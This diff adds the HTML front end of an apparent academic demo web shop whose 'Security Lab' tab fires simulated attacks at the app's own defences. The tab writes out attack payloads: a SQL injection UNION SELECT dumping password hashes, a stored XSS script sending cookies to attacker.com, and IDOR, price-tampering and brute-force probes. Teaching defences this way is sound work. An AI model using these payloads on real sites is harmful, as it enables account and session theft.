@@ -1,0 +1,541 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>CYBERSHIELD — Flagship Tech & Secure E-Commerce</title>
+  <link rel="stylesheet" href="style.css">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
+</head>
+<body>
+
+  <div class="top-bar">
+    <div>
+      <span>Free Express Delivery across India | UPI, RuPay & NetBanking Accepted | 256-Bit SSL Encrypted</span>
+    </div>
+    <div style="display:flex; gap:1rem;">
+      <a href="javascript:void(0)" onclick="switchTab('security')">Academic Project: Security Lab & Defense Center →</a>
+    </div>
+  </div>
+
+  <header>
+    <div class="header-inner">
+      <div class="brand" onclick="switchTab('home')">
+        <div class="brand-badge-icon">🛡️</div>
+        <div>
+          <div class="brand-text">CYBERSHIELD</div>
+          <div class="brand-sub">SECURE TECH STORE</div>
+        </div>
+      </div>
+
+      <div class="search-container">
+        <span class="search-icon-pos">🔍</span>
+        <input type="text" id="searchInput" class="search-input" placeholder="Search smartphones, laptops, audio, tokens...">
+      </div>
+
+      <nav class="nav-tabs">
+        <button class="nav-tab-btn active" data-tab="home">Home</button>
+        <button class="nav-tab-btn" data-tab="store">Store</button>
+        <button class="nav-tab-btn" data-tab="orders">My Orders</button>
+        <button class="nav-tab-btn" data-tab="security">Security Lab</button>
+      </nav>
+
+      <div class="header-right">
+        <div id="userHeaderSection"></div>
+        <button id="cartBtn" class="btn btn-primary">
+          <span>🛒</span> Cart (<span id="cartCount">0</span>)
+        </button>
+        <button id="themeToggleBtn" class="theme-toggle-btn" onclick="toggleTheme()" title="Switch Dark/Light Theme">☀️</button>
+      </div>
+    </div>
+  </header>
+
+  <main>
+    <section id="tab-home" class="tab-content">
+      <div class="landing-hero">
+        <h1>Next-Gen Electronics. Ironclad Security.</h1>
+        <p>Explore India's premier catalog of flagship smartphones, ultrabooks, audiophile gear, and tamper-proof hardware security tokens protected by zero-trust checkout encryption.</p>
+        <div style="display: flex; gap: 1rem; flex-wrap: wrap;">
+          <button class="btn btn-primary" onclick="switchTab('store')" style="padding: 0.85rem 1.75rem; font-size: 1rem;">
+            Shop Flagship Store →
+          </button>
+          <button class="btn btn-outline" onclick="filterAndSwitch('Security & Privacy')" style="padding: 0.85rem 1.5rem; font-size: 1rem;">
+            Explore Hardware Security 🔒
+          </button>
+        </div>
+      </div>
+
+      <div style="margin-bottom: 2rem;">
+        <h2 style="font-size: 1.5rem; font-weight: 800; color: var(--text-main); margin-bottom: 0.35rem;">Browse by Category</h2>
+        <p style="color: var(--text-muted); font-size: 0.9rem;">Select any category to jump directly into filtered catalog</p>
+      </div>
+
+      <div class="categories-grid-landing">
+        <div class="category-card-tile" onclick="filterAndSwitch('Mobiles & Tablets')">
+          <div class="category-tile-icon">📱</div>
+          <div class="category-tile-title">Mobiles & Tablets</div>
+          <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">iPhones, Galaxy, Pixels</div>
+        </div>
+        <div class="category-card-tile" onclick="filterAndSwitch('Laptops & Computers')">
+          <div class="category-tile-icon">💻</div>
+          <div class="category-tile-title">Laptops & Computers</div>
+          <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">MacBooks, XPS, ROG</div>
+        </div>
+        <div class="category-card-tile" onclick="filterAndSwitch('Headphones & Audio')">
+          <div class="category-tile-icon">🎧</div>
+          <div class="category-tile-title">Headphones & Audio</div>
+          <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">Sony, AirPods, Bose</div>
+        </div>
+        <div class="category-card-tile" onclick="filterAndSwitch('Smartwatches & Fitness')">
+          <div class="category-tile-icon">⌚</div>
+          <div class="category-tile-title">Smartwatches & Fitness</div>
+          <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">Apple Watch, Galaxy, Garmin</div>
+        </div>
+        <div class="category-card-tile" onclick="filterAndSwitch('Gaming & Accessories')">
+          <div class="category-tile-icon">🎮</div>
+          <div class="category-tile-title">Gaming & Accessories</div>
+          <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">PS5 Pro, Keyboards, Mice</div>
+        </div>
+        <div class="category-card-tile" onclick="filterAndSwitch('Security & Privacy')">
+          <div class="category-tile-icon">🔒</div>
+          <div class="category-tile-title">Security & Privacy</div>
+          <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">YubiKeys, IronKeys, Ledgers</div>
+        </div>
+      </div>
+
+      <div style="margin-bottom: 1.5rem; display: flex; justify-content: space-between; align-items: flex-end;">
+        <div>
+          <h2 style="font-size: 1.5rem; font-weight: 800; color: var(--text-main); margin-bottom: 0.35rem;">Featured Bestsellers</h2>
+          <p style="color: var(--text-muted); font-size: 0.9rem;">Customer favorites with certified Indian warranty and express dispatch</p>
+        </div>
+        <button class="btn btn-outline" onclick="switchTab('store')" style="font-size: 0.85rem;">View All Store Items →</button>
+      </div>
+
+      <div class="product-grid" id="homeFeaturedGrid" style="margin-bottom: 3.5rem;"></div>
+
+      <div class="trust-features-section">
+        <div class="trust-item-box">
+          <div class="trust-icon-wrap">🚚</div>
+          <div>
+            <div style="font-weight: 700; font-size: 0.95rem; color: var(--text-main);">Free Express Delivery</div>
+            <div style="font-size: 0.8rem; color: var(--text-muted);">Next-day delivery across 500+ Indian cities with real-time tracking</div>
+          </div>
+        </div>
+        <div class="trust-item-box">
+          <div class="trust-icon-wrap">🔒</div>
+          <div>
+            <div style="font-weight: 700; font-size: 0.95rem; color: var(--text-main);">Zero-Trust Security</div>
+            <div style="font-size: 0.8rem; color: var(--text-muted);">End-to-end AES-256-GCM encryption & Scrypt password protection</div>
+          </div>
+        </div>
+        <div class="trust-item-box">
+          <div class="trust-icon-wrap">🔄</div>
+          <div>
+            <div style="font-weight: 700; font-size: 0.95rem; color: var(--text-main);">7-Day Replacement</div>
+            <div style="font-size: 0.8rem; color: var(--text-muted);">100% genuine sealed boxes with official manufacturer brand warranty</div>
+          </div>
+        </div>
+        <div class="trust-item-box">
+          <div class="trust-icon-wrap">📜</div>
+          <div>
+            <div style="font-weight: 700; font-size: 0.95rem; color: var(--text-main);">Tamper-Proof Audit</div>
+            <div style="font-size: 0.8rem; color: var(--text-muted);">SIEM cryptographic hash-chain validates integrity of every transaction</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="tab-store" class="tab-content" style="display: none;">
+      <div style="margin-bottom: 1.75rem;">
+        <button onclick="switchTab('home')" class="btn btn-outline" style="margin-bottom:0.85rem;font-size:0.82rem;padding:0.35rem 0.85rem;">← Back to Home</button>
+        <h1 style="font-size: 1.85rem; font-weight: 800; color: var(--text-main); margin-bottom: 0.35rem;">Flagship Electronics & Security Gear</h1>
+        <p style="color: var(--text-muted); font-size: 0.9rem;">Browse premium smartphones, ultrabooks, audio systems, and hardware security tokens with zero-trust checkout protection.</p>
+      </div>
+
+      <div class="categories-bar" id="categoryFilter">
+        <button class="cat-btn active" data-cat="All">All Categories</button>
+        <button class="cat-btn" data-cat="Mobiles & Tablets">Mobiles & Tablets</button>
+        <button class="cat-btn" data-cat="Laptops & Computers">Laptops & Computers</button>
+        <button class="cat-btn" data-cat="Headphones & Audio">Headphones & Audio</button>
+        <button class="cat-btn" data-cat="Smartwatches & Fitness">Smartwatches & Fitness</button>
+        <button class="cat-btn" data-cat="Gaming & Accessories">Gaming & Accessories</button>
+        <button class="cat-btn" data-cat="Security & Privacy">Security & Privacy</button>
+      </div>
+
+      <div class="product-grid" id="productGrid"></div>
+    </section>
+
+    <section id="tab-orders" class="tab-content" style="display: none;">
+      <div style="background: var(--bg-card); border: 1px solid var(--border-color); border-radius: 12px; padding: 1.5rem;">
+        <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1.25rem;">
+          <div>
+            <h3 style="font-size: 1.3rem; font-weight: 700; color: var(--text-main);">My Orders & Invoices</h3>
+            <p style="color: var(--text-muted); font-size: 0.85rem;">Confidential order history protected by AES-256-GCM encryption and digital HMAC signatures.</p>
+          </div>
+          <button id="refreshOrdersBtn" class="btn btn-outline" style="font-size: 0.8rem;">Refresh</button>
+        </div>
+        <div id="ordersContainer"></div>
+      </div>
+    </section>
+
+    <section id="tab-security" class="tab-content" style="display: none;">
+      <div style="margin-bottom: 1.5rem;">
+        <h1 style="font-size: 1.85rem; font-weight: 800; color: var(--text-main); margin-bottom: 0.35rem;">Cybersecurity Lab & Defense Center</h1>
+        <p style="color: var(--text-muted); font-size: 0.9rem;">Dedicated academic laboratory inspecting real-world attack vectors, defense mechanisms, and tamper-evident SIEM telemetry.</p>
+      </div>
+
+      <div class="categories-bar" style="margin-bottom: 1.5rem;">
+        <button class="cat-btn active" data-sectab="pentest" onclick="switchSecTab('pentest')">⚡ Interactive Pentest Lab</button>
+        <button class="cat-btn" data-sectab="defense" onclick="switchSecTab('defense')">🛡️ OWASP Defense Architecture</button>
+        <button class="cat-btn" data-sectab="siem" onclick="switchSecTab('siem')">📋 Tamper-Evident SIEM Audit Logs</button>
+      </div>
+
+      <div id="sec-pentest" class="sec-subtab-content">
+        <div style="margin-bottom: 1.25rem;">
+          <h3 style="font-size: 1.25rem; font-weight: 700; color: var(--text-main);">Interactive Penetration Testing Laboratory</h3>
+          <p style="color: var(--text-muted); font-size: 0.85rem;">Execute simulated cyber attack probes to observe automated defensive boundaries, HTTP responses, and hash-chain telemetry.</p>
+        </div>
+
+        <div class="pentest-layout">
+          <div>
+            <div class="attack-tile">
+              <h4>1. SQL Injection (SQLi) Probe</h4>
+              <div class="attack-code">' UNION SELECT id, username, password_hash, salt, role, 0, '', 0, 0, '' FROM users--</div>
+              <button class="btn btn-danger" onclick="executeSimulatedAttack('sqli', '\' UNION SELECT id, username, password_hash, salt, role, 0, \'\', 0, 0, \'\' FROM users--')">
+                Launch SQLi Attack
+              </button>
+            </div>
+
+            <div class="attack-tile">
+              <h4>2. Stored Cross-Site Scripting (XSS)</h4>
+              <div class="attack-code">&lt;script&gt;fetch('https://attacker.com/steal?c='+document.cookie)&lt;/script&gt;</div>
+              <button class="btn btn-danger" onclick="executeSimulatedAttack('xss', '<script>fetch(\'https://attacker.com/steal?c=\'+document.cookie)</script>')">
+                Launch Stored XSS Attack
+              </button>
+            </div>
+
+            <div class="attack-tile">
+              <h4>3. Insecure Direct Object Reference (IDOR)</h4>
+              <div class="attack-code">GET /api/orders/1 (Requested by unprivileged customer Priya)</div>
+              <button class="btn btn-danger" onclick="executeSimulatedAttack('idor', 'Order #1 Unauthorized Request')">
+                Launch IDOR Exploit
+              </button>
+            </div>
+
+            <div class="attack-tile">
+              <h4>4. Cart Price Tampering Attack</h4>
+              <div class="attack-code">{"productId": 1, "clientClaimedTotal": 1.00}</div>
+              <button class="btn btn-danger" onclick="executeSimulatedAttack('price_tampering', 'Price Tamper: ₹1')">
+                Launch Price Tampering
+              </button>
+            </div>
+
+            <div class="attack-tile">
+              <h4>5. Brute Force Credential Guessing</h4>
+              <div class="attack-code">POST /api/auth/login [5 Rapid Dictionary Guesses]</div>
+              <button class="btn btn-danger" onclick="executeSimulatedAttack('brute_force', 'Dictionary Wordlist: 5 attempts')">
+                Launch Brute Force
+              </button>
+            </div>
+          </div>
+
+          <div>
+            <div class="console-box">
+              <div style="color: #9ca3af; font-size: 0.75rem; border-bottom: 1px solid var(--border-color); padding-bottom: 0.5rem; margin-bottom: 0.75rem; display: flex; justify-content: space-between;">
+                <span>DEFENSIVE TELEMETRY CONSOLE</span>
+                <button class="btn btn-outline" style="padding: 0.15rem 0.5rem; font-size: 0.7rem;" onclick="clearTelemetry()">Clear</button>
+              </div>
+              <div id="telemetryFeed">
+                <div style="color: #34d399;">[SYSTEM READY] Listening on defensive event loop. Click any attack probe on the left...</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div id="sec-defense" class="sec-subtab-content" style="display: none;">
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 1.5rem;">
+          <div style="background: var(--bg-card); border: 1px solid var(--border-color); border-radius: 12px; padding: 1.5rem;">
+            <h3 style="font-size: 1.2rem; font-weight: 700; color: #388e3c; margin-bottom: 1rem;">
+              OWASP Top 10 Security Architecture
+            </h3>
+            <div style="display: flex; flex-direction: column; gap: 0.85rem; font-size: 0.85rem;">
+              <div style="padding: 0.75rem; background: var(--subtle-box); border-radius: 6px; border-left: 3px solid #388e3c;">
+                <strong>A01: Broken Access Control & IDOR</strong>
+                <p style="color: var(--text-muted); font-size: 0.78rem;">Role-based authorization and object-level ownership checks enforce order isolation.</p>
+              </div>
+              <div style="padding: 0.75rem; background: var(--subtle-box); border-radius: 6px; border-left: 3px solid #388e3c;">
+                <strong>A02: Cryptographic Failures</strong>
+                <p style="color: var(--text-muted); font-size: 0.78rem;">Scrypt salted password hashing, AES-256-GCM encrypted shipping data, and HMAC-SHA256 receipt signing.</p>
+              </div>
+              <div style="padding: 0.75rem; background: var(--subtle-box); border-radius: 6px; border-left: 3px solid #388e3c;">
+                <strong>A03: Injection (SQLi & Stored XSS)</strong>
+                <p style="color: var(--text-muted); font-size: 0.78rem;">Parameterized database statements and context-aware HTML entity sanitization defang script execution.</p>
+              </div>
+              <div style="padding: 0.75rem; background: var(--subtle-box); border-radius: 6px; border-left: 3px solid #388e3c;">
+                <strong>A04: Business Logic Price Tampering</strong>
+                <p style="color: var(--text-muted); font-size: 0.78rem;">Server discards client-submitted item prices and verifies totals from SQLite master pricing.</p>
+              </div>
+            </div>
+          </div>
+
+          <div style="background: var(--bg-card); border: 1px solid var(--border-color); border-radius: 12px; padding: 1.5rem;">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+              <h3 style="font-size: 1.2rem; font-weight: 700; color: #60a5fa;">
+                Live HTTP Security Headers
+              </h3>
+              <button id="refreshHeadersBtn" class="btn btn-outline" style="font-size: 0.75rem; padding: 0.35rem 0.65rem;">Refresh</button>
+            </div>
+            <div id="headersContainer" style="font-family: var(--font-mono); font-size: 0.78rem; display: flex; flex-direction: column; gap: 0.65rem;"></div>
+          </div>
+        </div>
+      </div>
+
+      <div id="sec-siem" class="sec-subtab-content" style="display: none;">
+        <div style="background: var(--bg-card); border: 1px solid var(--border-color); border-radius: 12px; padding: 1.5rem;">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1.25rem;">
+            <div>
+              <h3 style="font-size: 1.3rem; font-weight: 700; color: var(--text-main);">Tamper-Evident SIEM Security Audit Log</h3>
+              <p style="color: var(--text-muted); font-size: 0.85rem;">Cryptographic blockchain-style hash chain: each record incorporates SHA-256 of the prior block to guarantee zero undetected tampering.</p>
+            </div>
+            <div style="display: flex; gap: 0.75rem;">
+              <button id="verifyAuditChainBtn" class="btn btn-primary">Verify Hash Chain</button>
+              <button id="simulateTamperBtn" class="btn btn-outline" style="color: #f87171; border-color: #f87171;">Simulate Tamper</button>
+            </div>
+          </div>
+
+          <div id="auditVerificationBanner" style="display:none; padding: 0.85rem 1.25rem; border-radius: 8px; margin-bottom: 1rem; font-size: 0.85rem;"></div>
+
+          <div style="overflow-x: auto;">
+            <table style="width: 100%; border-collapse: collapse; font-family: var(--font-mono); font-size: 0.8rem;">
+              <thead>
+                <tr style="background: var(--subtle-box); text-align: left;">
+                  <th style="padding: 0.75rem 1rem;">Index</th>
+                  <th style="padding: 0.75rem 1rem;">Timestamp</th>
+                  <th style="padding: 0.75rem 1rem;">Event</th>
+                  <th style="padding: 0.75rem 1rem;">Severity</th>
+                  <th style="padding: 0.75rem 1rem;">IP</th>
+                  <th style="padding: 0.75rem 1rem;">Details</th>
+                  <th style="padding: 0.75rem 1rem;">Hash</th>
+                </tr>
+              </thead>
+              <tbody id="logsTableBody"></tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <div id="authModal" class="modal-overlay">
+    <div class="modal-box">
+      <div class="modal-head">
+        <h3 id="authModalHeading">Sign In to CYBERSHIELD</h3>
+        <button class="modal-close-btn" onclick="closeAuthModal()">&times;</button>
+      </div>
+      <div class="modal-content">
+        <div style="background: rgba(40, 116, 240, 0.1); border: 1px solid rgba(40, 116, 240, 0.3); border-radius: 8px; padding: 0.75rem 1rem; margin-bottom: 1.25rem; display: flex; justify-content: space-between; align-items: center;">
+          <span style="font-size: 0.82rem; color: #93c5fd;">Browsing casually? You can skip and sign in later!</span>
+          <button class="btn btn-outline" style="padding: 0.3rem 0.75rem; font-size: 0.78rem;" onclick="closeAuthModal()">Skip & Browse</button>
+        </div>
+
+        <div class="auth-nav">
+          <button id="tabBtnSignIn" class="active" onclick="switchAuthMode('signin')">Sign In</button>
+          <button id="tabBtnSignUp" onclick="switchAuthMode('signup')">Create Account</button>
+        </div>
+
+        <div style="font-size: 0.78rem; font-weight: 600; color: var(--text-muted); margin-bottom: 0.4rem;">Quick 1-Click Login (Indian Profiles):</div>
+        <div class="quick-demo-grid">
+          <div class="quick-demo-item" onclick="loginDemoAccount('aarav')">
+            <div style="font-weight: 700; font-size: 0.85rem; color: var(--text-main);">👤 Aarav</div>
+            <div style="font-size: 0.72rem; color: #60a5fa;">Role: Customer</div>
+          </div>
+          <div class="quick-demo-item" onclick="loginDemoAccount('priya')">
+            <div style="font-weight: 700; font-size: 0.85rem; color: var(--text-main);">👤 Priya</div>
+            <div style="font-size: 0.72rem; color: #60a5fa;">Role: Customer (IDOR Test)</div>
+          </div>
+          <div class="quick-demo-item" onclick="loginDemoAccount('vikram_admin')">
+            <div style="font-weight: 700; font-size: 0.85rem; color: var(--text-main);">🛡️ Vikram</div>
+            <div style="font-size: 0.72rem; color: #fbbf24;">Role: Store Manager</div>
+          </div>
+          <div class="quick-demo-item" onclick="loginDemoAccount('karan_auditor')">
+            <div style="font-weight: 700; font-size: 0.85rem; color: var(--text-main);">🔍 Karan</div>
+            <div style="font-size: 0.72rem; color: #c084fc;">Role: Security Officer</div>
+          </div>
+        </div>
+
+        <form id="authForm" onsubmit="handleAuthSubmit(event)">
+          <div class="form-field">
+            <label>Username</label>
+            <input type="text" id="authUsername" class="form-control" placeholder="Enter username" required>
+          </div>
+          <div class="form-field">
+            <label>Password</label>
+            <input type="password" id="authPassword" class="form-control" placeholder="Enter password" required>
+            <div id="passwordPolicyHelp" style="display:none; font-size: 0.72rem; color: var(--text-muted); margin-top: 0.35rem;">
+              Must be 8+ chars, with uppercase, lowercase, number, and special character.
+            </div>
+          </div>
+          <button type="submit" id="authSubmitBtn" class="btn btn-primary" style="width: 100%; padding: 0.7rem; font-size: 0.95rem;">
+            Sign In
+          </button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <div id="productDetailModal" class="modal-overlay">
+    <div class="product-page-box">
+      <div class="product-page-header">
+        <div id="modalBreadcrumb" style="font-size: 0.82rem; color: var(--text-muted);">
+          Home &gt; Products &gt; Details
+        </div>
+        <button class="modal-close-btn" onclick="closeProductModal()">&times;</button>
+      </div>
+
+      <div class="product-page-scrollable">
+        <div class="product-detail-layout">
+          <div class="gallery-pane">
+            <img id="modalProductImg" src="" alt="Product" class="main-preview-img">
+            <div class="trust-badges-grid">
+              <div class="trust-badge-item">🛡️ 1 Year Brand Warranty</div>
+              <div class="trust-badge-item">🚚 Free Delivery in 24h</div>
+              <div class="trust-badge-item">🔄 7 Days Replacement</div>
+              <div class="trust-badge-item">🔒 100% Secure Payment</div>
+            </div>
+          </div>
+
+          <div class="info-pane">
+            <div id="modalProductCategory" style="font-size: 0.78rem; font-weight: 700; color: #60a5fa; text-transform: uppercase; margin-bottom: 0.35rem;">Category</div>
+            <h2 id="modalProductTitle" style="font-size: 1.45rem; font-weight: 800; color: var(--text-main); line-height: 1.35; margin-bottom: 0.5rem;">Product Name</h2>
+
+            <div style="display: flex; align-items: center; gap: 0.75rem; margin-bottom: 0.85rem;">
+              <span id="modalProductRating" style="background: #2e7d32; color: #fff; padding: 0.2rem 0.55rem; border-radius: 4px; font-size: 0.82rem; font-weight: 700;">★ 4.9</span>
+              <span id="modalProductReviewsCount" style="color: var(--text-muted); font-size: 0.82rem;">2,420 ratings & verified reviews</span>
+            </div>
+
+            <div style="padding: 0.85rem 0; border-top: 1px solid var(--border-color); border-bottom: 1px solid var(--border-color); margin-bottom: 0.85rem;">
+              <div style="display: flex; align-items: baseline; gap: 0.75rem;">
+                <span id="modalProductPrice" style="font-size: 1.9rem; font-weight: 900; color: var(--text-main);">₹0</span>
+                <span id="modalProductOriginalPrice" style="font-size: 1rem; color: var(--text-muted); text-decoration: line-through;">₹0</span>
+                <span id="modalProductDiscountBadge" style="background: #388e3c; color: #fff; font-size: 0.75rem; font-weight: 700; padding: 0.2rem 0.5rem; border-radius: 4px;">10% OFF</span>
+              </div>
+              <div style="font-size: 0.75rem; color: var(--text-muted); margin-top: 0.25rem;">Inclusive of all taxes. No Cost EMI available starting from ₹1,499/month.</div>
+            </div>
+
+            <div class="bank-offer-box">
+              <div style="font-weight: 700; color: #60a5fa; margin-bottom: 0.25rem;">🏷️ Payment & Bank Offers:</div>
+              <div>• 10% Instant Discount on HDFC, ICICI & SBI Bank Credit Cards</div>
+              <div>• Extra ₹5,000 off on exchange of older smartphones & laptops</div>
+            </div>
+
+            <div style="font-size: 0.82rem; color: #10b981; font-weight: 600; margin-bottom: 1.25rem;">
+              ✓ In Stock | Free Delivery to <strong>Piyush - Mumbai 400053</strong> by Tomorrow
+            </div>
+
+            <div style="display: flex; gap: 0.85rem; margin-bottom: 1.5rem;">
+              <button id="modalAddToCartBtn" class="btn btn-primary" style="flex: 1; padding: 0.85rem; font-size: 0.95rem;">
+                🛒 Add to Cart
+              </button>
+              <button id="modalBuyNowBtn" class="btn btn-buy-now" style="flex: 1; padding: 0.85rem; font-size: 0.95rem;">
+                ⚡ Buy Now
+              </button>
+            </div>
+
+            <div style="font-size: 0.85rem; color: var(--text-main); line-height: 1.6;" id="modalProductDesc"></div>
+          </div>
+        </div>
+
+        <div style="margin-bottom: 2.5rem;">
+          <h3 style="font-size: 1.15rem; font-weight: 700; color: var(--text-main); margin-bottom: 0.75rem; border-bottom: 1px solid var(--border-color); padding-bottom: 0.5rem;">
+            Technical Specifications & Key Features
+          </h3>
+          <table class="specs-table" id="modalSpecsTable"></table>
+        </div>
+
+        <div style="margin-bottom: 2.5rem;">
+          <h3 style="font-size: 1.15rem; font-weight: 700; color: var(--text-main); margin-bottom: 0.75rem; border-bottom: 1px solid var(--border-color); padding-bottom: 0.5rem;">
+            Customers Who Viewed This Also Bought (Related Products)
+          </h3>
+          <div class="related-grid" id="modalRelatedGrid"></div>
+        </div>
+
+        <div>
+          <h3 style="font-size: 1.15rem; font-weight: 700; color: var(--text-main); margin-bottom: 0.75rem; border-bottom: 1px solid var(--border-color); padding-bottom: 0.5rem;">
+            Verified Customer Reviews
+          </h3>
+          <div id="modalReviewsList" style="max-height: 200px; overflow-y: auto; margin-bottom: 1.25rem; display: flex; flex-direction: column; gap: 0.5rem;"></div>
+
+          <div style="background: var(--bg-card); padding: 1.15rem; border-radius: 8px; border: 1px solid var(--border-color);">
+            <div style="font-size: 0.85rem; font-weight: 700; color: #60a5fa; margin-bottom: 0.5rem;">
+              Write a Review (Cross-Site Scripting XSS Filter Test)
+            </div>
+            <div style="display: flex; gap: 0.5rem; margin-bottom: 0.5rem;">
+              <input type="text" id="reviewCommentInput" class="form-control" placeholder="Write feedback or test injection payload <script>alert(1)</script>...">
+              <select id="reviewRatingInput" class="form-control" style="width: 85px;">
+                <option value="5">5 ★</option>
+                <option value="4">4 ★</option>
+                <option value="3">3 ★</option>
+              </select>
+            </div>
+            <button id="submitReviewBtn" class="btn btn-primary" style="font-size: 0.82rem; padding: 0.45rem 1rem;">
+              Post Review
+            </button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div id="cartModal" class="modal-overlay">
+    <div class="modal-box">
+      <div class="modal-head">
+        <h3>🛒 Shopping Cart & Secure Checkout</h3>
+        <button class="modal-close-btn" onclick="closeCartModal()">&times;</button>
+      </div>
+      <div class="modal-content">
+        <div id="cartItemsList" style="margin-bottom: 1rem;"></div>
+
+        <div style="display: flex; justify-content: flex-end; margin-bottom: 1rem;">
+          <button id="clearCartBtn" class="delete-btn" onclick="clearEntireCart()">🗑️ Clear Cart</button>
+        </div>
+
+        <div class="form-field">
+          <label>Delivery Address in India</label>
+          <input type="text" id="checkoutAddress" class="form-control" value="Flat 402, Skyline Towers, Andheri West, Mumbai, Maharashtra 400053">
+          <div style="font-size: 0.72rem; color: #10b981; margin-top: 0.25rem;">🔒 Encrypted using AES-256-GCM before writing to database.</div>
+        </div>
+
+        <div class="form-field">
+          <label>Payment Method (Card / UPI)</label>
+          <input type="text" id="checkoutCard" class="form-control" value="4532 8923 1109 4242" maxlength="19">
+          <div style="font-size: 0.72rem; color: #60a5fa; margin-top: 0.25rem;">💳 Card Masking: Only last 4 digits stored (•••• 4242).</div>
+        </div>
+
+        <div style="background: rgba(239, 68, 68, 0.08); border: 1px solid rgba(239, 68, 68, 0.3); padding: 0.65rem 0.85rem; border-radius: 6px; margin-bottom: 1.25rem;">
+          <label style="display: flex; align-items: center; gap: 0.5rem; font-size: 0.8rem; cursor: pointer;">
+            <input type="checkbox" id="tamperPriceCheckbox">
+            <span style="color: #f87171; font-weight: 700;">Simulate Price Tampering Attack (Override total to ₹1)</span>
+          </label>
+        </div>
+
+        <div style="display: flex; justify-content: space-between; align-items: center; padding: 1rem 0; border-top: 1px solid var(--border-color);">
+          <div>
+            <div style="font-size: 0.75rem; color: var(--text-muted);">Total (Incl. all taxes):</div>
+            <div style="font-size: 1.4rem; font-weight: 800; color: var(--text-main);" id="cartModalTotal">₹0</div>
+          </div>
+          <button id="checkoutSubmitBtn" class="btn btn-success" style="padding: 0.75rem 1.75rem; font-size: 0.95rem;">
+            Place Order
+          </button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div id="toastContainer" class="toast-holder"></div>
+
+  <script src="app.js"></script>
+</body>
+</html>
